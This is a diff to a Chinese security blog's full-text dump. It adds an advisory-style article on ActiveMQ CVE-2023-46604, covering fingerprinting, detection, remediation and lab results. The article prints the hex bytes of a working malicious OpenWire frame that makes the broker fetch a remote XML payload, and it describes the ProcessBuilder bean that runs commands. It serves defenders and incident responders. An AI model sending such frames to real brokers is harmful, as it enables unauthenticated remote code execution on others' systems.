@@ -2,7 +2,7 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 209 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 210 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
 
@@ -2943,6 +2943,127 @@ wevtutil qe Security /q:"*[System[(EventID=4625)]]" /c:20 /f:text
 3. **只查 HKLM 启动项会漏用户级持久化**，用 `Win32_StartupCommand` 补上。
 
 延伸阅读：[Linux 应急响应：先止损，再取证](https://www.souljian.cn/p/linux-incident-response-steps/) · [时间线分析](https://www.souljian.cn/p/forensic-timeline-analysis/) · [EDR 专项：从告警到攻击链还原](https://www.souljian.cn/p/edr-alert-attack-chain/) · [威胁情报落地](https://www.souljian.cn/p/threat-intelligence-ioc-usage/)
+
+
+----
+<!-- article: https://www.souljian.cn/p/activemq-cve-2023-46604-openwire-rce/ -->
+# ActiveMQ CVE-2023-46604：OpenWire 反序列化未认证 RCE
+
+- URL: https://www.souljian.cn/p/activemq-cve-2023-46604-openwire-rce/
+- 分类: 漏洞
+- 标签: ActiveMQ、CVE-2023-46604、OpenWire、反序列化、RCE、漏洞应急
+- 发布: 2026-12-03 / 更新: 2026-12-05
+- 摘要: ActiveMQ CVE-2023-46604 影响 5.18.3、5.17.6、5.16.7、5.15.16 之前的版本，OpenWire 反序列化可在未认证下触发 RCE。本文给出资产识别、日志与网络侧检测要点，以及升级与隔离的修复路径。
+
+
+## 一句话结论
+
+Apache ActiveMQ 5.18.3、5.17.6、5.16.7、5.15.16 之前的版本，OpenWire 反序列化会把帧里的类名字符串直接实例化，攻击者只要能连上默认 61616 端口，无需凭据即可让 broker 执行类路径上的类，拿到 RCE。暴露在公网的实例按「可能已被拿下」处置。
+
+## 影响面与版本边界
+
+| 分支 | 受影响版本 | 修复版本 |
+|---|---|---|
+| 5.18.x | 低于 5.18.3 | 5.18.3 |
+| 5.17.x | 低于 5.17.6 | 5.17.6 |
+| 5.16.x | 低于 5.16.7 | 5.16.7 |
+| 5.15.x | 低于 5.15.16 | 5.15.16 |
+
+默认 OpenWire 端口 61616。前提是目标确实开了 OpenWire 连接器；只开其它协议端口的实例暴露面不等同。
+
+我在隔离环境实测（ActiveMQ **5.17.3**，vulhub 镜像，JDK 11.0.16，容器只监听 `127.0.0.1`）：仅在 61616 上就能完成整个利用链，**全程没碰 8161**——`curl -u admin:admin http://127.0.0.1:8161/` 返回 `302`（跳转登录页），说明管理端活着，但利用不依赖它。资产侧要查两类：自建 MQ 集群，以及被其它系统当依赖带进来的 ActiveMQ。
+
+## 为什么不需要认证
+
+- OpenWire 是二进制帧协议。TCP 连上之后，客户端先发 `WireFormatInfo` 帧，双方协商编码参数（是否缓存对象、帧大小上限之类），协商完成后才发 `ConnectionInfo` 携带用户名密码。
+- 问题在于**解码发生在协议层，早于任何业务层的身份校验**。连接对象读到帧就交给 `BaseDataStreamMarshaller` 的子类还原成 Java 对象，这一步不检查调用者是谁。
+- 具体危险点是 `BaseDataStreamMarshaller.createThrowable(...)`：服务端要还原一个异常对象时，会用帧里传来的类名字符串去做类加载，并调用该类的 `String` 构造函数。这里没有白名单、没有类型校验，等于把「用哪个类」的决定权交给了对端。
+- **实测确认认证拦不住**：在 broker 的 `activemq.xml` 里加 `simpleAuthenticationPlugin`（一个账号，密码 `s3cret`），重启后日志显示插件已加载；再从没有凭据的客户端发同一帧，`/tmp/activeMQ-RCE-success` **照样被创建**，broker 日志里没有一条认证失败。认证发生在 `ConnectionInfo` 之后，而这条路径在 `WireFormatInfo` 阶段就已经把类实例化了。
+- 能力边界取决于 classpath：加载的是**进程本地已有的类**，能否从「实例化」走到「执行」，取决于发行包依赖里有没有带 `String` 构造函数、且构造函数里会干实事的类。5.17.3 自带 `spring-context`，`org.springframework.context.support.ClassPathXmlApplicationContext` 就是那个「会干实事」的入口：传一个 XML 地址，构造时就会去拉取并解析，`<bean class="java.lang.ProcessBuilder" init-method="start">` 直接拉起进程。
+
+## 怎么判断目标是不是 ActiveMQ
+
+```bash
+# 1) 端口是否开放（服务识别未必能认出 ActiveMQ）
+nmap -Pn -p 61616 --open <target>
+
+# 2) 连上什么都别发，看服务端主动吐的第一帧（实验 C）
+nc -w 3 <target> 61616 | head -c 96 | xxd
+
+# 3) 响应里的明文魔术字（最快的一条指纹）
+nc -w 3 <target> 61616 | head -c 342 | strings | head
+
+# 4) Web 控制台（默认端口需按本环境核实）
+curl -sS -I --max-time 5 http://<target>:8161/
+```
+
+判断依据按可靠性排序：
+
+1. **连上就有 342 字节的二进制问候**：`00 00 01 52 01 41 63 74 69 76 65 4d 51 …` —— 前 4 字节是长度（`0x152` = 338，加前缀共 342），第 5 字节 `0x01` 是 `WireFormatInfo` 命令类型，紧跟 ASCII **`ActiveMQ`**。后面是明文属性名：`StackTraceEnabled`、`PlatformDetails`、`CacheEnabled`、`TcpNoDelay`。**所以「连上没 banner」这个说法是错的**——不是没有，是二进制且带明文魔术字，`strings` 一看就出来。
+2. **帧结构**：`长度前缀(4字节) + 命令类型(1字节) + 命令体`。恶意帧长这样（实测）：
+
+```
+0000  00 00 00 20 1f 00 00 00 01 01 00 00 00 01 01 01
+0010  00 42 6f 72 67 2e 73 70 72 69 6e 67 66 72 61 6d
+0020  65 77 6f 72 6b 2e 63 6f 6e 74 65 78 74 2e 73 75
+0030  70 70 6f 72 74 2e 43 6c 61 73 73 50 61 74 68 58
+0040  6d 6c 41 70 70 6c 69 63 61 74 69 6f 6e 43 6f 6e
+0050  74 65 78 74 01 00 19 68 74 74 70 3a 2f 2f 31 37
+0060  32 2e 31 37 2e 30 2e 33 2f 70 6f 63 2e 78 6d 6c
+```
+
+整帧 112 字节（`0000`–`0060`）。声明长度是 `0x20`（32 字节），实际发了 112 字节；`00 42` 是 66 字节的类名长度，`00 19` 是 25 字节的 URL 长度，两者都是明文。
+3. **主动握手**：伪造一个符合规范的 `WireFormatInfo` 帧发过去，服务端会回自己的 `WireFormatInfo`；用官方客户端连一次看是否握手成功，比猜 banner 靠谱。
+4. **管理端特征**：Web 控制台的标题、静态资源路径、响应头是好旁证（实测 `curl -u admin:admin http://host:8161/` 返回 `302`，跳登录页），但它和 61616 的暴露状态是两件事，别混为一谈。
+5. **资产收敛**：空间测绘语法（如 `port="61616"`）叠加组织名/网段拉出公网暴露清单，再和 CMDB 对账。
+
+## 检测与排查
+
+**日志侧：成功攻击在日志里基本是「静默」的。** 这一点和很多文章写的相反，我实测了两次（一次未认证、一次开 `simpleAuthenticationPlugin`），RCE 成功后 `data/activemq.log` **没有** `ClassNotFoundException`、没有 `BaseDataStreamMarshaller` 堆栈、没有任何 ERROR —— 全文件 45 行，只有启动信息和两条我自己 `nc` 探活造成的 `Frame size of 1 GB larger than max allowed 100 MB` 警告。原因不难理解：类被成功实例化并执行了，**没有异常可记**。
+
+所以日志不是主检测面，只能当辅助：`grep -iE "Frame size|Transport Connection to|ClassNotFound"` 能抓到「畸形帧/异常连接」，但抓不到「打得漂亮的那一次」。反过来说，**「日志干净」不能证明没被打过**。
+
+**网络侧**。几个值得追的信号：
+
+- 短连接、极少帧、握手后立刻出现异常帧：正常客户端不会在没建消费者时先发异常对象。
+- 帧里有明文的 Java 全限定类名和 URL 片段：实测抓到的帧里 `org.springframework.context.support.ClassPathXmlApplicationContext` 和 `http://172.17.0.3/poc.xml` **都是原样明文**，把这两个特征串起来就是一条高置信规则：`content:"ClassPathXmlApplicationContext"` 或 `content:"ApplicationContext"` 且同一条流里出现 `http://`。
+- **Java 进程对外拉 XML**：这是最好用的一条。反连服务器（nginx）的访问日志里留下了：
+
+```
+172.17.0.2 - - [05/Dec/2026:08:17:47 +0000] "GET /poc.xml HTTP/1.1" 200 579 "-" "Java/11.0.16"
+```
+
+`User-Agent: Java/11.0.16` —— broker 的 JVM 自己去把载荷拉下来了。**任何 MQ 服务器主动去 GET 一个陌生地址的 XML，基本都是被打。**
+- broker 主机出现**由 Java 进程发起的**对外 HTTP/HTTPS 连接，尤其是陌生域名：MQ 正常只连数据库和 downstream，突然外连最脏。
+
+**EDR/主机侧**。实测最硬的证据是**文件落地**：`docker exec <container> ls -l /tmp` 里多了 `-rw-r--r-- 1 root root 0 ... activeMQ-RCE-success`，属主是运行 broker 的用户（容器里是 root，生产上通常是 `activemq` 用户）。进程侧同样成立但更难抓：`ProcessBuilder` 拉起的 `touch` 是短命子进程，几毫秒就退出，靠 `ps` 轮询很容易漏，得靠 eBPF/EDR 的进程创建事件。所以主机侧规则优先做「broker 用户新建可执行/临时文件」和「java 进程 fork 子进程」，不要指望事后 `ps` 能看见。
+
+**排查动作**：导出 61616 最近连接来源做基线比对；列出未打补丁实例；可疑机器先留内存和磁盘镜像，再决定是否重启（重启丢现场）。
+
+## 修复与缓解
+
+1. **升级是唯一根治**：升到 5.18.3 / 5.17.6 / 5.16.7 / 5.15.16 或更高。跨大版本先看官方 migration 说明，别直接覆盖 jar。
+2. **不需要 OpenWire 就关掉**：从 `activemq.xml` 移除 OpenWire 的 `transportConnector`，只留业务在用的协议。很多实例的 61616 是「装完就这样」，根本没人用。
+3. **网络隔离**：61616 不对公网开，安全组只放行固定来源；确认监听没绑在 0.0.0.0 上。能内网就内网。
+4. **窗口期临时手段**：上游 ACL、只允许受信主机、IDS 拦异常帧。这些只是拖时间，不是修复。
+5. **纵深**：broker 降权、容器化、限制 JVM 出网、收敛 classpath——再出反序列化洞时也拿不到能用的类。
+6. **按可能失陷处置**：曾公网暴露且未升级的实例，查进程、计划任务、持久化、出网记录，轮换 broker 及相关凭据，别只打补丁结案。
+
+## 实验记录（隔离环境实测）
+
+环境：ActiveMQ **5.17.3**（`vulhub/activemq:5.17.3`），JDK **11.0.16**，Docker 26.1.4，宿主 CentOS 7.9；容器只发布到 `127.0.0.1`，全程不出网。
+
+| # | 实验 | 结果 |
+|---|---|---|
+| A | 只开 61616 能不能打 | **能**。8161 返回 302（跳登录页），全程未访问；利用只依赖 61616 |
+| B | classpath 能否走到执行 | **能**。`ClassPathXmlApplicationContext` 构造时拉取 XML，`<bean class="java.lang.ProcessBuilder" init-method="start">` 拉起 `touch`，容器 `/tmp` 出现 `activeMQ-RCE-success` |
+| C | 连上有没有 banner | **有**。服务端立即发 342 字节 `WireFormatInfo`，第 5 字节 `0x01`，随后 ASCII `ActiveMQ` 魔术字 —— 「没 banner」的说法不成立 |
+| D | 帧结构 | `长度(4B) + 命令类型(1B) + 命令体`；恶意帧声明长度 `0x20`、实际 112 字节，类名与 URL 明文 |
+| E | 日志会不会留堆栈 | **不留**。成功路径 `activemq.log` 零 ERROR、零堆栈（全文 45 行）；只有畸形帧会留 `Frame size of 1 GB larger than max allowed 100 MB` |
+| F | 流量特征 | 帧内明文类名 + URL；反连服务器日志出现 `User-Agent: Java/11.0.16` 拉取 `poc.xml` |
+| G | 主机侧 | `/tmp` 出现 0 字节标记文件；子进程瞬时存在，事后 `ps` 抓不到 |
+| H | 认证能不能拦 | **不能**。开启 `simpleAuthenticationPlugin` 后重启，无凭据发同一帧，标记文件照样被创建，日志无认证失败记录 |
+
 
 
 ----
